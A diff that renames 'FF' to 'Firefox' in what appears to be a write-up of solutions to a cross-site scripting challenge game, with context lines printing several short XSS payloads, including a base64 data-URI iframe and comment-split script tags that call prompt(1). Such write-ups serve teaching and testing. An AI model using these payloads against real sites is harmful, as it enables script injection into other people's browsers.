@@ -86,7 +86,7 @@ function escape(input) {
 }
 ```
 ### Solutions
-FF and MSIE shortest solution (**29 chars**):
+Firefox and MSIE shortest solution (**29 chars**):
 ```html
 <svg><script>prompt&#40;1)<b>
 ```
@@ -665,7 +665,7 @@ In level 14 we must get across a few restrictions:
 * You can’t load anything from any URI scheme except for: `data:`
 * The characters \, &, and % are blocked, so you can’t hide the lower case xss in hex / decimal encoding (`&#00;`, `\x00`, `%00`, etc..)
  
-One solution working in Firefox is to use the data scheme and hide the payload in base64. This will work because FF accepts "BASE64" as an encoding definition (compared to other browsers that require "base64" in lower case).
+One solution working in Firefox is to use the data scheme and hide the payload in base64. This will work because Firefox accepts "BASE64" as an encoding definition (compared to other browsers that require "base64" in lower case).
  
 The remaining challenge is to craft a payload that will be represented upper case chars of base64. This can be achieved by using an upper case payload. for example, the following payload:
  
@@ -695,7 +695,7 @@ function escape(input) {
  
 ### Solutions
  
-The following is a **94 chars** solution for FF:
+The following is a **94 chars** solution for Firefox:
  
 ```
 "><IFRAME/SRC="x:text/html;base64,ICA8U0NSSVBUIC8KU1JDCSA9SFRUUFM6UE1UMS5NTD4JPC9TQ1JJUFQJPD4=
@@ -751,13 +751,13 @@ The following is a universal **57 character** solution:
 "><svg><!--#--><script><!--#-->prompt(1<!--#-->)</script>
 ```
  
-In FF and MSIE, the closing `</script>` is not required, which leads to a **42 character** solution:
+In Firefox and MSIE, the closing `</script>` is not required, which leads to a **42 character** solution:
  
 ```html
 "><svg><!--#--><script><!--#-->prompt(1)</
 ```
 
-In latest FF Aurora builds, we can also use the following **35 character** solution - thanks to the newly introduced feature called "Template Strings":
+In latest Firefox Aurora builds, we can also use the following **35 character** solution - thanks to the newly introduced feature called "Template Strings":
 
 ```html
 "><script>`#${prompt(1)}#`</script>
